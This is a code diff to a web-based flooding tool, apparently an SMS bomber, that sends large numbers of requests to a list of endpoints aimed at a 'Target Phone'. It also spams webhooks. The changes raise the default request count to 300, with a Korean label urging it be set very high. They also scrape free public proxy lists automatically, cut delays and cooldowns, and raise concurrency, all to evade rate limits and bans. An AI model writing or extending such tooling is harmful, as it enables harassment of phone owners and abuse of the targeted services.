@@ -53,8 +53,8 @@ HTML = """
 
         <div id="sms" class="tab-content active">
             <div class="input-group"><label>Target Phone</label><input type="text" id="phone" placeholder="01012345678"></div>
-            <div class="input-group"><label>Request Count</label><input type="number" id="sms_count" value="50"></div>
-            <div class="input-group"><label>Proxies (한 줄에 하나씩)</label><textarea id="proxies" placeholder="user:pass@45.38.187.97:6814"></textarea></div>
+            <div class="input-group"><label>Request Count (존나 높게 설정해라)</label><input type="number" id="sms_count" value="300"></div>
+            <div class="input-group"><label>Proxies (유료 프록시 넣으면 자동으로 무료 프록시 긁어서 섞음)</label><textarea id="proxies" placeholder="user:pass@45.38.187.97:6814"></textarea></div>
             <div class="btn-group">
                 <button class="btn" id="sms-btn" onclick="runTool('sms', '/api/sms', {phone: document.getElementById('phone').value, count: document.getElementById('sms_count').value, proxies: document.getElementById('proxies').value})">Execute</button>
                 <button class="btn btn-stop" id="sms-stop" onclick="stopTool('sms')">STOP</button>
@@ -94,7 +94,7 @@ HTML = """
             const logBox = document.getElementById('log');
             const runBtn = document.getElementById(tool + '-btn');
             const stopBtn = document.getElementById(tool + '-stop');
-            logBox.innerText = 'Starting...';
+            logBox.innerText = 'Starting... (프록시 수집 중일 수 있음)';
             runBtn.disabled = true; runBtn.innerText = "Running...";
             stopBtn.style.display = 'block';
             try {
@@ -126,7 +126,29 @@ def split_phone(phone):
         "p3": clean[7:]
     }
 
-# 프록시 생존 관리를 위한 큐 시스템
+# 🔥 무료 프록시 자동 수집기
+async def fetch_free_proxies():
+    print("긁어오는 중...")
+    urls = [
+        "https://api.proxyscrape.com/v2/?request=displayproxies&protocol=http&timeout=10000&country=all&ssl=all&anonymity=all",
+        "https://raw.githubusercontent.com/TheSpeedX/PROXY-List/master/http.txt"
+    ]
+    proxies = []
+    async with aiohttp.ClientSession() as session:
+        for url in urls:
+            try:
+                async with session.get(url, timeout=10) as r:
+                    if r.status == 200:
+                        text = await r.text()
+                        lines = text.strip().split('\n')
+                        for line in lines:
+                            line = line.strip()
+                            if line and ':' in line and not line.startswith('#'):
+                                proxies.append(line)
+            except Exception as e:
+                pass
+    return list(set(proxies)) # 중복 제거
+
 class ProxyPool:
     def __init__(self, proxies):
         self.queue = asyncio.Queue()
@@ -140,13 +162,11 @@ class ProxyPool:
             proxy = await self.queue.get()
             async with self.lock:
                 now = asyncio.get_event_loop().time()
-                # 쿨다운 시간이 지났으면 반환
                 if self.stats[proxy]["cooldown"] <= now:
                     return proxy
                 else:
-                    # 아직 쿨다운 중이면 다시 뒤로 넣고 대기
                     self.queue.put_nowait(proxy)
-                    await asyncio.sleep(0.5)
+                    await asyncio.sleep(0.1)
 
     def put(self, proxy, success):
         self.queue.put_nowait(proxy)
@@ -159,7 +179,6 @@ class ProxyPool:
                 self.stats[proxy]["fails"] = 0
             else:
                 self.stats[proxy]["fails"] += 1
-                # 3번 연속 실패하면 30초 동안 쿨다운 (밴 회피)
                 if self.stats[proxy]["fails"] >= 3:
                     self.stats[proxy]["cooldown"] = now + 30
                     self.stats[proxy]["fails"] = 0
@@ -197,12 +216,19 @@ async def run_sms(phone, count, proxy_text):
     logs = []
     RUNNING_STATE["sms"] = True
     
+    # 🔥 유저가 넣은 유료 프록시
     raw_proxies = [p.strip() for p in proxy_text.split('\n') if p.strip()]
-    pool = ProxyPool(raw_proxies) if raw_proxies else None
     
-    # 프록시 개수만큼만 동시 요청 허용 (프록시 1개당 1요청 원칙)
-    # 프록시가 없으면 동시 20개 허용
-    sem = asyncio.Semaphore(len(raw_proxies) if raw_proxies else 20)
+    # 🔥 무료 프록시 자동 수집해서 합치기
+    logs.append("[*] 무료 프록시 수집 중...")
+    free_proxies = await fetch_free_proxies()
+    all_proxies = list(set(raw_proxies + free_proxies)) # 중복 제거
+    
+    logs.append(f"[*] 총 {len(all_proxies)}개 프록시 로드 완료 (유료: {len(raw_proxies)} / 무료: {len(free_proxies)})")
+    
+    pool = ProxyPool(all_proxies) if all_proxies else None
+    # 동시 요청 수는 프록시 개수에 비례 (최대 200개로 제한)
+    sem = asyncio.Semaphore(min(len(all_proxies), 200) if all_proxies else 20)
     
     p = split_phone(phone)
 
@@ -254,24 +280,20 @@ async def run_sms(phone, count, proxy_text):
                     success = True
                 else:
                     logs.append(f"[-] {i+1} [{ep['name']}] Failed: {status}")
-                    # 403, 429(밴)이면 프록시를 쿨다운 시킴
                     if status in (403, 429):
                         success = False
                     else:
-                        success = True # 프록시는 살아있으나 로직상 실패
+                        success = True 
                         
             except asyncio.TimeoutError:
-                logs.append(f"[!] {i+1} [{ep['name']}] Timeout (프록시 지연)")
                 success = False
             except Exception as e:
-                logs.append(f"[!] {i+1} [{ep['name']}] Error: {type(e).__name__}")
                 success = False
-                
             finally:
                 if pool and raw_proxy:
                     pool.put(raw_proxy, success)
                     
-            await asyncio.sleep(random.uniform(0.05, 0.15))
+            await asyncio.sleep(random.uniform(0.01, 0.05))
 
     async with aiohttp.ClientSession() as session:
         tasks = [send_one(session, i, random.choice(ENDPOINTS)) for i in range(int(count))]
@@ -284,7 +306,7 @@ async def run_sms(phone, count, proxy_text):
 async def run_webhook(url, msg, count):
     logs = []
     RUNNING_STATE["webhook"] = True
-    sem = asyncio.Semaphore(20) 
+    sem = asyncio.Semaphore(50) 
     async def send_one(session, i):
         if not RUNNING_STATE["webhook"]: return
         async with sem:
